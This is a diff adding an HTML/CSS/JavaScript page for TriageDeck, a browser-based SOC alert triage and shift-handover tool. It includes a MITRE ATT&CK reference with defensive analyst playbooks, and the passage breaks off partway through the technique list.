@@ -1,0 +1,3309 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>TriageDeck — SOC alert triage &amp; shift handover</title>
+<meta name="description" content="Turn a raw SIEM alert export into a risk-ranked triage queue with MITRE ATT&CK mapping and a shift handover brief. Runs entirely in your browser.">
+<meta name="color-scheme" content="dark">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%230a0e13'/%3E%3Cpath d='M9 21l4-9 3 6 2-4 5 7z' fill='%232dd4bf'/%3E%3C/svg%3E">
+<style>
+/* TriageDeck — dark SOC console theme. No external fonts, no frameworks. */
+
+:root {
+  --bg: #080b10;
+  --bg-2: #0c1118;
+  --panel: #101822;
+  --panel-2: #0d141d;
+  --line: #1c2836;
+  --line-2: #263547;
+  --text: #e8eef6;
+  --dim: #8fa0b6;
+  --dim-2: #62748c;
+  --accent: #2dd4bf;
+  --accent-2: #7c9cff;
+  --critical: #ff4d6d;
+  --high: #ff9f43;
+  --medium: #ffd166;
+  --low: #4cc9f0;
+  --info: #8d99ae;
+  --ok: #3ddc97;
+  --mono: ui-monospace, "SF Mono", SFMono-Regular, Menlo, Consolas, "Liberation Mono", monospace;
+  --sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Inter, Roboto, "Helvetica Neue", Arial, sans-serif;
+  --radius: 10px;
+}
+
+* { box-sizing: border-box; }
+
+html, body { margin: 0; padding: 0; }
+
+body {
+  background: radial-gradient(1200px 600px at 15% -10%, #101c26 0%, var(--bg) 55%) fixed;
+  color: var(--text);
+  font-family: var(--sans);
+  font-size: 14px;
+  line-height: 1.45;
+  -webkit-font-smoothing: antialiased;
+}
+
+body.dragging::after {
+  content: "Drop the export to import";
+  position: fixed;
+  inset: 0;
+  display: grid;
+  place-items: center;
+  background: rgba(8, 12, 18, 0.82);
+  border: 2px dashed var(--accent);
+  color: var(--accent);
+  font-size: 18px;
+  z-index: 200;
+  pointer-events: none;
+}
+
+#file-warning {
+  background: #3a2a00;
+  color: #ffd166;
+  padding: 10px 16px;
+  font-size: 13px;
+  border-bottom: 1px solid #5c4400;
+}
+
+code { font-family: var(--mono); font-size: 0.92em; background: rgba(255,255,255,0.06); padding: 1px 5px; border-radius: 4px; }
+
+.app { min-height: 100vh; display: flex; flex-direction: column; }
+
+/* ------------------------------------------------------------------ topbar */
+
+.topbar {
+  display: flex;
+  align-items: center;
+  gap: 18px;
+  padding: 10px 20px;
+  border-bottom: 1px solid var(--line);
+  background: rgba(10, 15, 21, 0.92);
+  backdrop-filter: blur(8px);
+  position: sticky;
+  top: 0;
+  z-index: 40;
+}
+
+.brand { display: flex; align-items: center; gap: 10px; min-width: 200px; }
+.brand-mark { width: 32px; height: 32px; flex: none; }
+.brand-text { display: flex; flex-direction: column; line-height: 1.1; }
+.brand-name { font-weight: 650; letter-spacing: 0.2px; font-size: 15px; }
+.brand-sub { color: var(--dim-2); font-size: 11px; letter-spacing: 0.4px; text-transform: uppercase; }
+
+.tabs { display: flex; gap: 4px; flex: 1; }
+
+.tab {
+  background: transparent;
+  border: 1px solid transparent;
+  color: var(--dim);
+  font: inherit;
+  font-size: 13px;
+  padding: 7px 12px;
+  border-radius: 8px;
+  cursor: pointer;
+  display: inline-flex;
+  align-items: center;
+  gap: 7px;
+}
+.tab:hover { color: var(--text); background: rgba(255,255,255,0.04); }
+.tab.active { color: var(--text); background: rgba(45, 212, 191, 0.1); border-color: rgba(45, 212, 191, 0.25); }
+
+.badge {
+  font-family: var(--mono);
+  font-size: 11px;
+  background: var(--critical);
+  color: #150408;
+  border-radius: 20px;
+  padding: 1px 7px;
+  font-weight: 700;
+}
+.badge.zero { background: var(--line-2); color: var(--dim); }
+
+.topbar-right { display: flex; align-items: center; gap: 10px; }
+
+.shift { display: flex; flex-direction: column; text-align: right; line-height: 1.2; }
+.shift > span:first-child { font-size: 12px; font-weight: 600; }
+.shift-line { font-size: 11px; color: var(--dim-2); font-family: var(--mono); }
+
+.chip {
+  font-size: 11px;
+  padding: 3px 9px;
+  border-radius: 20px;
+  border: 1px solid var(--line-2);
+  color: var(--dim);
+  white-space: nowrap;
+}
+.chip-demo { border-color: #6b5200; background: rgba(255, 209, 102, 0.1); color: var(--medium); }
+.chip-live { border-color: rgba(45, 212, 191, 0.3); background: rgba(45, 212, 191, 0.08); color: var(--accent); }
+
+/* ----------------------------------------------------------------- buttons */
+
+.btn {
+  font: inherit;
+  font-size: 13px;
+  color: var(--text);
+  background: #16202c;
+  border: 1px solid var(--line-2);
+  border-radius: 8px;
+  padding: 7px 13px;
+  cursor: pointer;
+  white-space: nowrap;
+  transition: background 0.12s, border-color 0.12s;
+}
+.btn:hover { background: #1c2836; border-color: #33465c; }
+.btn.primary { background: var(--accent); color: #04211d; border-color: var(--accent); font-weight: 600; }
+.btn.primary:hover { background: #48e6d1; }
+.btn.ghost { background: transparent; }
+.btn.danger { color: var(--critical); border-color: rgba(255, 77, 109, 0.35); background: transparent; }
+.btn.danger:hover { background: rgba(255, 77, 109, 0.1); }
+.btn.small { padding: 5px 10px; font-size: 12px; }
+.btn.icon { padding: 4px 9px; font-size: 16px; line-height: 1; }
+.btn.active { background: rgba(45, 212, 191, 0.16); border-color: rgba(45, 212, 191, 0.4); color: var(--accent); }
+.btn:disabled { opacity: 0.45; cursor: not-allowed; }
+
+.filebtn { position: relative; overflow: hidden; display: inline-flex; align-items: center; }
+.filebtn input { position: absolute; inset: 0; opacity: 0; cursor: pointer; }
+
+/* ------------------------------------------------------------------- main */
+
+main { flex: 1; padding: 18px 20px 8px; max-width: 1500px; width: 100%; margin: 0 auto; }
+.view.hidden { display: none; }
+
+.kpi-row { display: grid; grid-template-columns: repeat(4, 1fr); gap: 12px; margin-bottom: 14px; }
+
+.kpi {
+  background: linear-gradient(180deg, #111a25, #0d141d);
+  border: 1px solid var(--line);
+  border-radius: var(--radius);
+  padding: 13px 16px;
+  display: flex;
+  flex-direction: column;
+  gap: 2px;
+}
+.kpi-label { font-size: 11px; text-transform: uppercase; letter-spacing: 0.6px; color: var(--dim-2); }
+.kpi-value { font-size: 26px; font-weight: 620; font-family: var(--mono); letter-spacing: -0.5px; }
+.kpi-sub { font-size: 11px; color: var(--dim); }
+.kpi.warn { border-color: rgba(255, 77, 109, 0.35); }
+.kpi.warn .kpi-value { color: var(--critical); }
+
+.panel {
+  background: var(--panel);
+  border: 1px solid var(--line);
+  border-radius: var(--radius);
+  padding: 16px;
+}
+.panel h3 { margin: 0 0 10px; font-size: 13px; text-transform: uppercase; letter-spacing: 0.7px; color: var(--dim); font-weight: 600; }
+.panel h3.mt { margin-top: 20px; }
+.panel-head { display: flex; justify-content: space-between; align-items: flex-start; gap: 16px; margin-bottom: 12px; }
+.panel-head h3 { margin: 0; }
+.caption { color: var(--dim); font-size: 12px; margin: 4px 0 0; }
+.dim { color: var(--dim); }
+.small { font-size: 12px; }
+.mono { font-family: var(--mono); font-size: 12.5px; }
+.mt { margin-top: 14px; }
+
+.grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+
+/* ------------------------------------------------------------------ table */
+
+.table-panel { padding: 0; overflow: hidden; }
+
+.toolbar { display: flex; gap: 10px; align-items: center; padding: 12px 14px; border-bottom: 1px solid var(--line); flex-wrap: wrap; }
+.toolbar.second { padding: 8px 14px; background: var(--panel-2); }
+
+.search {
+  flex: 1;
+  min-width: 240px;
+  background: #0a1017;
+  border: 1px solid var(--line-2);
+  border-radius: 8px;
+  color: var(--text);
+  font: inherit;
+  font-size: 13px;
+  padding: 8px 12px;
+}
+.search:focus, .select:focus, input:focus, textarea:focus, select:focus {
+  outline: none;
+  border-color: rgba(45, 212, 191, 0.5);
+  box-shadow: 0 0 0 3px rgba(45, 212, 191, 0.08);
+}
+
+.select {
+  background: #0a1017;
+  border: 1px solid var(--line-2);
+  border-radius: 8px;
+  color: var(--text);
+  font: inherit;
+  font-size: 12.5px;
+  padding: 8px 10px;
+}
+
+.toggle { display: inline-flex; align-items: center; gap: 7px; font-size: 12.5px; color: var(--dim); cursor: pointer; }
+.toggle input { accent-color: var(--accent); }
+
+.sev-chips { display: flex; gap: 6px; flex-wrap: wrap; }
+.chipbtn {
+  font: inherit;
+  font-size: 11.5px;
+  padding: 4px 11px;
+  border-radius: 20px;
+  border: 1px solid var(--line-2);
+  background: transparent;
+  color: var(--dim);
+  cursor: pointer;
+}
+.chipbtn:hover { color: var(--text); }
+.chipbtn.on { color: #08110f; font-weight: 600; }
+.chipbtn.sev-critical.on { background: var(--critical); border-color: var(--critical); color: #210409; }
+.chipbtn.sev-high.on { background: var(--high); border-color: var(--high); color: #211100; }
+.chipbtn.sev-medium.on { background: var(--medium); border-color: var(--medium); color: #211a00; }
+.chipbtn.sev-low.on { background: var(--low); border-color: var(--low); color: #001820; }
+.chipbtn.sev-info.on { background: var(--info); border-color: var(--info); color: #10151c; }
+.keys { margin-left: auto; font-family: var(--mono); }
+
+.table-wrap { overflow-x: auto; }
+
+table { width: 100%; border-collapse: collapse; font-size: 13px; }
+
+thead th {
+  text-align: left;
+  font-size: 10.5px;
+  text-transform: uppercase;
+  letter-spacing: 0.7px;
+  color: var(--dim-2);
+  font-weight: 600;
+  padding: 10px 12px;
+  border-bottom: 1px solid var(--line);
+  background: var(--panel-2);
+  position: sticky;
+  top: 0;
+  z-index: 2;
+}
+
+tbody tr { border-bottom: 1px solid rgba(28, 40, 54, 0.6); cursor: pointer; }
+tbody tr:hover { background: rgba(255, 255, 255, 0.025); }
+tbody tr.selected { background: rgba(45, 212, 191, 0.07); box-shadow: inset 2px 0 0 var(--accent); }
+tbody td { padding: 9px 12px; vertical-align: middle; }
+
+.col-risk { width: 84px; }
+.col-time { width: 92px; }
+.col-rule { min-width: 260px; }
+.col-tech { width: 120px; }
+
+.risk-cell { display: flex; align-items: center; gap: 8px; }
+.risk-num { font-family: var(--mono); font-size: 13px; font-weight: 600; width: 24px; text-align: right; }
+.risk-bar { display: block; width: 44px; height: 4px; background: #1a2532; border-radius: 3px; overflow: hidden; }
+.risk-bar i { display: block; height: 100%; }
+
+.pill {
+  font-size: 10.5px;
+  font-weight: 700;
+  letter-spacing: 0.4px;
+  text-transform: uppercase;
+  padding: 3px 8px;
+  border-radius: 5px;
+  display: inline-block;
+}
+.sev-critical { color: var(--critical); background: rgba(255, 77, 109, 0.13); }
+.sev-high { color: var(--high); background: rgba(255, 159, 67, 0.13); }
+.sev-medium { color: var(--medium); background: rgba(255, 209, 102, 0.13); }
+.sev-low { color: var(--low); background: rgba(76, 201, 240, 0.13); }
+.sev-info { color: var(--info); background: rgba(141, 153, 174, 0.13); }
+
+.col-time em { display: block; font-style: normal; font-size: 11px; color: var(--dim-2); font-family: var(--mono); }
+.col-time em.over, .over { color: var(--critical); }
+
+.rule { display: block; font-weight: 500; }
+.logsrc { display: block; font-style: normal; font-size: 11px; color: var(--dim-2); }
+
+.tech { font-family: var(--mono); font-size: 12px; color: var(--accent-2); }
+.col-tech em { display: block; font-style: normal; font-size: 11px; color: var(--dim-2); }
+
+.status { font-size: 11px; padding: 3px 8px; border-radius: 5px; border: 1px solid var(--line-2); color: var(--dim); white-space: nowrap; }
+.st-new { color: var(--text); }
+.st-triage { color: var(--low); border-color: rgba(76, 201, 240, 0.35); }
+.st-escalated { color: var(--high); border-color: rgba(255, 159, 67, 0.4); background: rgba(255, 159, 67, 0.08); }
+.st-closed-tp { color: var(--ok); border-color: rgba(61, 220, 151, 0.3); }
+.st-closed-fp { color: var(--dim-2); }
+
+.empty { padding: 48px 24px; text-align: center; color: var(--dim); }
+.empty strong { display: block; color: var(--text); margin-bottom: 6px; font-size: 15px; }
+.empty-actions { display: flex; gap: 10px; justify-content: center; margin-top: 16px; }
+.empty-panel { text-align: center; padding: 40px; }
+
+/* ---------------------------------------------------------------- overview */
+
+.barlist { display: flex; flex-direction: column; gap: 7px; }
+.barrow { display: grid; grid-template-columns: 120px 1fr 40px; gap: 10px; align-items: center; font-size: 12px; }
+.barlabel { color: var(--dim); display: flex; align-items: center; gap: 6px; }
+.dot { width: 8px; height: 8px; border-radius: 2px; display: inline-block; }
+.bartrack { height: 8px; background: #16202c; border-radius: 4px; overflow: hidden; }
+.bartrack i { display: block; height: 100%; border-radius: 4px; }
+.barval { text-align: right; font-family: var(--mono); color: var(--dim); }
+
+.spark { width: 100%; height: 70px; background: #0a1017; border: 1px solid var(--line); border-radius: 8px; margin-top: 4px; }
+
+.plainlist { list-style: none; margin: 0; padding: 0; display: flex; flex-direction: column; gap: 8px; }
+.plainlist li { display: flex; justify-content: space-between; gap: 12px; font-size: 12.5px; border-bottom: 1px solid rgba(28,40,54,0.5); padding-bottom: 7px; }
+.plainlist li:last-child { border-bottom: none; }
+
+/* ---------------------------------------------------------------- handover */
+
+.brief {
+  background: #080d13;
+  border: 1px solid var(--line);
+  border-radius: 8px;
+  padding: 16px;
+  font-family: var(--mono);
+  font-size: 12px;
+  line-height: 1.6;
+  color: #cfdae7;
+  white-space: pre-wrap;
+  max-height: 60vh;
+  overflow: auto;
+  margin: 12px 0 0;
+}
+
+.row-actions { display: flex; gap: 8px; align-items: center; }
+.row-actions.wrap { flex-wrap: wrap; }
+
+.field { display: flex; flex-direction: column; gap: 5px; margin-top: 12px; font-size: 12px; color: var(--dim); }
+.field.slim { margin-top: 10px; }
+.field input, .field textarea, .field select, #import-text, #note-input, #close-reason {
+  background: #0a1017;
+  border: 1px solid var(--line-2);
+  border-radius: 8px;
+  color: var(--text);
+  font: inherit;
+  font-size: 13px;
+  padding: 8px 10px;
+  width: 100%;
+}
+.field-row { display: flex; gap: 10px; }
+.field-row .field { flex: 1; }
+
+/* ----------------------------------------------------------------- drawer */
+
+.drawer {
+  position: fixed;
+  top: 0;
+  right: 0;
+  bottom: 0;
+  width: min(560px, 100vw);
+  background: #0c131b;
+  border-left: 1px solid var(--line-2);
+  box-shadow: -20px 0 60px rgba(0, 0, 0, 0.55);
+  transform: translateX(100%);
+  transition: transform 0.18s ease;
+  overflow-y: auto;
+  z-index: 60;
+}
+.drawer.open { transform: translateX(0); }
+.drawer-head {
+  display: flex;
+  justify-content: space-between;
+  gap: 14px;
+  padding: 18px 20px;
+  border-bottom: 1px solid var(--line);
+  position: sticky;
+  top: 0;
+  background: #0c131b;
+  z-index: 2;
+}
+.drawer-head h2 { margin: 8px 0 4px; font-size: 18px; line-height: 1.3; }
+.drawer-body { padding: 18px 20px 40px; }
+.drawer-body section { margin-top: 22px; }
+.drawer-body h4 { margin: 0 0 10px; font-size: 12px; text-transform: uppercase; letter-spacing: 0.7px; color: var(--dim); }
+
+.meta-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 8px 16px; margin-bottom: 14px; }
+.meta { display: flex; flex-direction: column; }
+.meta span { font-size: 10.5px; text-transform: uppercase; letter-spacing: 0.5px; color: var(--dim-2); }
+.meta em { font-style: normal; font-family: var(--mono); font-size: 12.5px; word-break: break-all; }
+
+.desc { color: #c8d5e3; font-size: 13px; background: #0a1017; border-left: 2px solid var(--line-2); padding: 10px 12px; border-radius: 0 8px 8px 0; overflow-wrap: anywhere; word-break: break-word; }
+.drawer .meta em { overflow-wrap: anywhere; }
+
+.factors { display: flex; flex-direction: column; gap: 8px; }
+.factor { display: grid; grid-template-columns: 118px 1fr 54px; gap: 8px; align-items: center; font-size: 12px; }
+.factor .f-label { color: var(--dim); }
+.factor .f-track { height: 7px; background: #16202c; border-radius: 4px; overflow: hidden; }
+.factor .f-track i { display: block; height: 100%; background: linear-gradient(90deg, #2dd4bf, #7c9cff); }
+.factor .f-pts { font-family: var(--mono); text-align: right; }
+.factor .f-pts em { color: var(--dim-2); font-style: normal; font-size: 11px; }
+.factor .f-detail { grid-column: 1 / -1; color: var(--dim-2); font-size: 11px; margin-top: -4px; }
+
+.tech-card { background: #0a1017; border: 1px solid var(--line); border-radius: 8px; padding: 14px; }
+.tech-head { display: flex; align-items: baseline; gap: 10px; flex-wrap: wrap; }
+.tech-id { font-family: var(--mono); color: var(--accent-2); font-size: 13px; }
+.tech-name { font-weight: 600; }
+.link { margin-left: auto; color: var(--accent); font-size: 12px; text-decoration: none; }
+.link:hover { text-decoration: underline; }
+.tech-card p { margin: 8px 0 0; font-size: 12.5px; color: #c2cfdd; }
+.steps { margin: 12px 0 0; padding-left: 20px; font-size: 12.5px; color: #c2cfdd; display: flex; flex-direction: column; gap: 6px; }
+
+.notes { list-style: none; margin: 10px 0 0; padding: 0; font-size: 12.5px; display: flex; flex-direction: column; gap: 6px; }
+.notes li { border-left: 2px solid var(--line-2); padding-left: 10px; }
+.notes em { font-style: normal; font-family: var(--mono); color: var(--dim-2); margin-right: 6px; font-size: 11px; }
+.note-row { display: flex; gap: 8px; }
+.note-row input { flex: 1; }
+
+.raw { margin-top: 22px; }
+.raw summary { cursor: pointer; color: var(--dim); font-size: 12px; text-transform: uppercase; letter-spacing: 0.6px; }
+.raw pre { background: #080d13; border: 1px solid var(--line); border-radius: 8px; padding: 12px; font-size: 11.5px; overflow-x: auto; color: #b9c8d8; }
+
+/* ------------------------------------------------------------------ modal */
+
+.modal {
+  position: fixed;
+  inset: 0;
+  background: rgba(4, 7, 11, 0.72);
+  display: grid;
+  place-items: center;
+  z-index: 80;
+  padding: 20px;
+}
+.modal[hidden] { display: none; }
+.modal-card {
+  background: var(--panel);
+  border: 1px solid var(--line-2);
+  border-radius: 14px;
+  width: min(760px, 100%);
+  max-height: 88vh;
+  overflow-y: auto;
+  padding: 20px;
+}
+.modal-head { display: flex; justify-content: space-between; gap: 16px; align-items: flex-start; }
+.modal-head h2 { margin: 0; font-size: 17px; }
+.modal-foot { display: flex; justify-content: flex-end; gap: 10px; margin-top: 16px; }
+#import-text { margin-top: 12px; font-family: var(--mono); font-size: 12px; resize: vertical; }
+.import-summary { margin: 14px 0 10px; font-size: 13px; color: var(--dim); }
+.import-summary strong { color: var(--text); }
+.map-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px 12px; }
+.error { color: var(--critical); }
+
+/* ------------------------------------------------------------------ toast */
+
+.toast {
+  position: fixed;
+  left: 50%;
+  bottom: 26px;
+  transform: translate(-50%, 20px);
+  background: #16202c;
+  border: 1px solid var(--line-2);
+  color: var(--text);
+  padding: 10px 16px;
+  border-radius: 9px;
+  font-size: 13px;
+  opacity: 0;
+  pointer-events: none;
+  transition: opacity 0.18s, transform 0.18s;
+  z-index: 120;
+  max-width: 80vw;
+}
+.toast.show { opacity: 1; transform: translate(-50%, 0); }
+.toast.ok { border-color: rgba(45, 212, 191, 0.4); }
+.toast.warn { border-color: rgba(255, 159, 67, 0.45); }
+
+/* ------------------------------------------------------------------- foot */
+
+.foot {
+  display: flex;
+  justify-content: space-between;
+  gap: 16px;
+  padding: 12px 22px;
+  color: var(--dim-2);
+  font-size: 11.5px;
+  border-top: 1px solid var(--line);
+  margin-top: 18px;
+}
+
+/* -------------------------------------------------------------- responsive */
+
+@media (max-width: 1100px) {
+  .kpi-row { grid-template-columns: repeat(2, 1fr); }
+  .grid-2 { grid-template-columns: 1fr; }
+  .brand-sub, .shift-line, .keys { display: none; }
+}
+
+@media (max-width: 720px) {
+  .topbar { flex-wrap: wrap; gap: 10px; }
+  .tabs { order: 3; width: 100%; overflow-x: auto; }
+  .kpi-row { grid-template-columns: 1fr 1fr; }
+  .map-grid { grid-template-columns: 1fr 1fr; }
+  .drawer { width: 100vw; }
+  main { padding: 12px; }
+}
+
+</style>
+</head>
+<body>
+<div id="file-warning" hidden>
+  This page needs to be served over HTTP. Browsers block ES modules on <code>file://</code>.
+  Run <code>python3 -m http.server</code> in this folder, or open the hosted URL.
+</div>
+
+<div class="app">
+  <header class="topbar">
+    <div class="brand">
+      <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true">
+        <rect width="32" height="32" rx="7" fill="#0e1620" stroke="#1d2836"></rect>
+        <path d="M9 21l4-9 3 6 2-4 5 7z" fill="#2dd4bf"></path>
+      </svg>
+      <div class="brand-text">
+        <span class="brand-name">TriageDeck</span>
+        <span class="brand-sub">SOC triage &amp; handover</span>
+      </div>
+    </div>
+
+    <nav class="tabs" role="tablist">
+      <button class="tab active" data-tab="queue" role="tab">Queue <span id="queue-badge" class="badge">0</span></button>
+      <button class="tab" data-tab="overview" role="tab">Overview</button>
+      <button class="tab" data-tab="handover" role="tab">Handover</button>
+      <button class="tab" data-tab="data" role="tab">Data &amp; settings</button>
+    </nav>
+
+    <div class="topbar-right">
+      <span id="source-chip" class="chip" hidden></span>
+      <div class="shift">
+        <span id="org-name">SOC</span>
+        <span class="shift-line"><span id="shift-label">06:00–14:00</span> · <span id="analyst-label">Set your name</span></span>
+      </div>
+      <button class="btn" id="btn-import">Import export</button>
+      <button class="btn ghost" id="btn-demo">Demo</button>
+    </div>
+  </header>
+
+  <main>
+    <section id="view-queue" class="view">
+      <div class="kpi-row" id="queue-kpis"></div>
+      <div class="panel table-panel">
+        <div class="toolbar">
+          <input id="f-q" class="search" type="search" placeholder="Search rule, host, user, IP or technique    ( / )" autocomplete="off">
+          <select id="f-status" class="select" aria-label="Status filter">
+            <option value="open">Open + escalated</option>
+            <option value="all">All statuses</option>
+            <option value="new">New</option>
+            <option value="triage">In triage</option>
+            <option value="escalated">Escalated</option>
+            <option value="closed-tp">Closed — true positive</option>
+            <option value="closed-fp">Closed — false positive</option>
+          </select>
+          <select id="f-tactic" class="select" aria-label="Tactic filter">
+            <option value="">All tactics</option>
+            <option value="initial-access">Initial Access</option>
+            <option value="execution">Execution</option>
+            <option value="persistence">Persistence</option>
+            <option value="privilege-escalation">Privilege Escalation</option>
+            <option value="defense-evasion">Defense Evasion</option>
+            <option value="credential-access">Credential Access</option>
+            <option value="discovery">Discovery</option>
+            <option value="lateral-movement">Lateral Movement</option>
+            <option value="collection">Collection</option>
+            <option value="command-and-control">Command and Control</option>
+            <option value="exfiltration">Exfiltration</option>
+            <option value="impact">Impact</option>
+          </select>
+          <select id="f-sort" class="select" aria-label="Sort order">
+            <option value="risk">Sort: risk score</option>
+            <option value="newest">Sort: newest first</option>
+            <option value="oldest">Sort: oldest first</option>
+            <option value="severity">Sort: severity</option>
+            <option value="host">Sort: host</option>
+          </select>
+          <label class="toggle"><input type="checkbox" id="f-breached"> Past SLA</label>
+        </div>
+        <div class="toolbar second">
+          <div class="sev-chips">
+            <button class="chipbtn sev-critical" data-sev="Critical">Critical</button>
+            <button class="chipbtn sev-high" data-sev="High">High</button>
+            <button class="chipbtn sev-medium" data-sev="Medium">Medium</button>
+            <button class="chipbtn sev-low" data-sev="Low">Low</button>
+            <button class="chipbtn sev-info" data-sev="Info">Info</button>
+          </div>
+          <span class="dim small" id="queue-count"></span>
+          <span class="dim small keys">j / k move · e escalate · c close TP · x close FP · Esc close</span>
+        </div>
+
+        <div class="table-wrap">
+          <table id="alert-table">
+            <thead>
+              <tr>
+                <th class="col-risk">Risk</th>
+                <th>Band</th>
+                <th class="col-time">Time</th>
+                <th class="col-rule">Alert</th>
+                <th>Host</th>
+                <th>User</th>
+                <th class="col-tech">Technique</th>
+                <th>Status</th>
+              </tr>
+            </thead>
+            <tbody id="queue-body"></tbody>
+          </table>
+          <div id="queue-empty" class="empty" hidden></div>
+        </div>
+      </div>
+    </section>
+
+    <section id="view-overview" class="view hidden"></section>
+    <section id="view-handover" class="view hidden"></section>
+    <section id="view-data" class="view hidden"></section>
+  </main>
+
+  <footer class="foot">
+    <span>TriageDeck · all processing stays in this browser · no alert data leaves the device</span>
+    <span id="save-state">Saved locally</span>
+  </footer>
+</div>
+
+<aside id="drawer" class="drawer" hidden aria-label="Alert detail"></aside>
+
+<div id="modal-import" class="modal" hidden>
+  <div class="modal-card">
+    <div class="modal-head">
+      <div>
+        <h2>Import a SIEM export</h2>
+        <p class="caption">CSV or JSON from any SIEM, EDR or log platform. Drop a file anywhere on this page, choose one, or paste the contents.</p>
+      </div>
+      <button id="import-close" class="btn icon" aria-label="Close">×</button>
+    </div>
+    <div class="row-actions">
+      <label class="btn filebtn">Choose file<input type="file" id="import-file" accept=".csv,.json,.ndjson,.txt"></label>
+      <span class="dim small">or drop it anywhere</span>
+    </div>
+    <textarea id="import-text" rows="6" placeholder="Paste CSV or JSON here — for example an alert export with AlertTime, RuleName, Severity, SourceIP, HostName, UserName columns"></textarea>
+    <div id="import-preview"></div>
+    <div class="modal-foot">
+      <button id="import-cancel" class="btn ghost">Cancel</button>
+      <button id="import-run" class="btn primary" disabled>Import</button>
+    </div>
+  </div>
+</div>
+
+<div id="toast" class="toast"></div>
+
+<script>
+/* ---- js/mitre.js ---- */
+// MITRE ATT&CK reference used by TriageDeck.
+// IDs, names and tactic assignments follow the public ATT&CK Enterprise matrix.
+// "weight" feeds the risk model: higher = more direct path to an adversary objective.
+// "steps" is the analyst playbook shown on each alert. It is triage guidance, not
+// a substitute for the organisation's own runbook.
+
+const TACTICS = {
+  'reconnaissance':       { name: 'Reconnaissance',        short: 'Recon',      weight: 5  },
+  'resource-development': { name: 'Resource Development',  short: 'Resource',   weight: 4  },
+  'initial-access':       { name: 'Initial Access',        short: 'Initial',    weight: 14 },
+  'execution':            { name: 'Execution',             short: 'Execution',  weight: 12 },
+  'persistence':          { name: 'Persistence',           short: 'Persistence',weight: 13 },
+  'privilege-escalation': { name: 'Privilege Escalation',  short: 'PrivEsc',    weight: 17 },
+  'defense-evasion':      { name: 'Defense Evasion',       short: 'Evasion',    weight: 12 },
+  'credential-access':    { name: 'Credential Access',     short: 'Creds',      weight: 18 },
+  'discovery':            { name: 'Discovery',             short: 'Discovery',  weight: 7  },
+  'lateral-movement':     { name: 'Lateral Movement',      short: 'Lateral',    weight: 16 },
+  'collection':           { name: 'Collection',            short: 'Collection', weight: 11 },
+  'command-and-control':  { name: 'Command and Control',   short: 'C2',         weight: 15 },
+  'exfiltration':         { name: 'Exfiltration',          short: 'Exfil',      weight: 18 },
+  'impact':               { name: 'Impact',                short: 'Impact',     weight: 20 }
+};
+
+const TECHNIQUES = {
+  'T1110': {
+    name: 'Brute Force', tactics: ['credential-access'], weight: 17,
+    summary: 'Repeated authentication attempts against one account or service in an attempt to guess a password.',
+    detection: 'A burst of failed authentications from one source, or against one account, well above the account baseline.',
+    steps: [
+      'Check for a successful logon from the same source or to the same account after the failures. A success here changes this to an incident.',
+      'Look at the source IP reputation and whether it is a proxy, VPN or hosting range rather than the user\'s normal network.',
+      'Confirm with the account owner whether the activity is theirs before locking or resetting anything.',
+      'If a success followed the failures, treat the session as compromised: revoke sessions, reset credentials, and review what the account touched.'
+    ]
+  },
+  'T1110.001': {
+    name: 'Password Guessing', tactics: ['credential-access'], weight: 16,
+    summary: 'Password guessing against a single account, typically over SSH or a web login.',
+    detection: 'Many failed SSH or application logins for one account from a small set of sources.',
+    steps: [
+      'Check auth logs for a successful login from the same source in the same window.',
+      'Confirm the source is not a vulnerability scanner or an authorised test.',
+      'Rate-limit or block the source at the perimeter if it is external and unapproved.',
+      'Notify the account owner and review the account for added keys or users.'
+    ]
+  },
+  'T1110.003': {
+    name: 'Password Spraying', tactics: ['credential-access'], weight: 17,
+    summary: 'One or a few passwords tried against many accounts to stay under lockout thresholds.',
+    detection: 'A small number of failures per account across a large number of accounts from the same source or user agent.',
+    steps: [
+      'List every account touched and check each for a success in the same window.',
+      'Check the source IP and user agent against known corporate egress.',
+      'Force a password reset for any account that authenticated successfully.',
+      'Block the source and add the pattern to the identity protection policy.'
+    ]
+  },
+  'T1078': {
+    name: 'Valid Accounts', tactics: ['initial-access', 'persistence', 'privilege-escalation', 'defense-evasion'], weight: 18,
+    summary: 'Use of legitimate credentials, so the activity looks like normal user behaviour.',
+    detection: 'A successful authentication that breaks the account\'s normal pattern: new geography, new device, unusual hour, or impossible travel.',
+    steps: [
+      'Compare the sign-in against the account\'s 30-day baseline: device, ASN, country, hour.',
+      'Contact the account owner through a channel you already trust, not the one the alert came from.',
+      'If unconfirmed, revoke sessions and tokens, reset the password, and require re-registration of MFA.',
+      'Review what the session did: mail rules, file downloads, new OAuth grants, mailbox delegation.'
+    ]
+  },
+  'T1078.004': {
+    name: 'Cloud Accounts', tactics: ['initial-access', 'persistence', 'privilege-escalation'], weight: 17,
+    summary: 'Use of valid cloud identity credentials from an unusual location or client.',
+    detection: 'Risk-flagged cloud sign-in: unfamiliar location, anonymous proxy, or a token used from two countries within minutes.',
+    steps: [
+      'Pull the full sign-in log for the identity: IP, client app, conditional-access result.',
+      'Check for token replay: same token used from two geographies.',
+      'Revoke refresh tokens and require a fresh MFA challenge.',
+      'Review audit logs for new app consents, role assignments and mailbox rules.'
+    ]
+  },
+  'T1621': {
+    name: 'Multi-Factor Authentication Request Generation', tactics: ['credential-access'], weight: 17,
+    summary: 'Repeated MFA prompts sent until the user approves one to stop the noise ("MFA fatigue").',
+    detection: 'A burst of push notifications for one identity, especially with denials followed by an approval.',
+    steps: [
+      'Treat a denied-then-approved sequence as a likely compromise and act on it immediately.',
+      'Revoke sessions and reset the credential; move the account to number matching or FIDO2.',
+      'Call the user on a known number to confirm whether they approved a prompt.',
+      'Check what the session did after approval: mailbox rules, downloads, new devices.'
+    ]
+  },
+  'T1059.001': {
+    name: 'PowerShell', tactics: ['execution'], weight: 14,
+    summary: 'PowerShell used to run attacker commands, often with encoded or obfuscated arguments.',
+    detection: 'Encoded commands, download cradles, hidden windows, or PowerShell spawned by an Office process.',
+    steps: [
+      'Decode the command line (base64 for -EncodedCommand) and record what it does.',
+      'Identify the parent process. Office, browser or script host parents raise the priority.',
+      'Check for network connections and dropped files from the same host in the same window.',
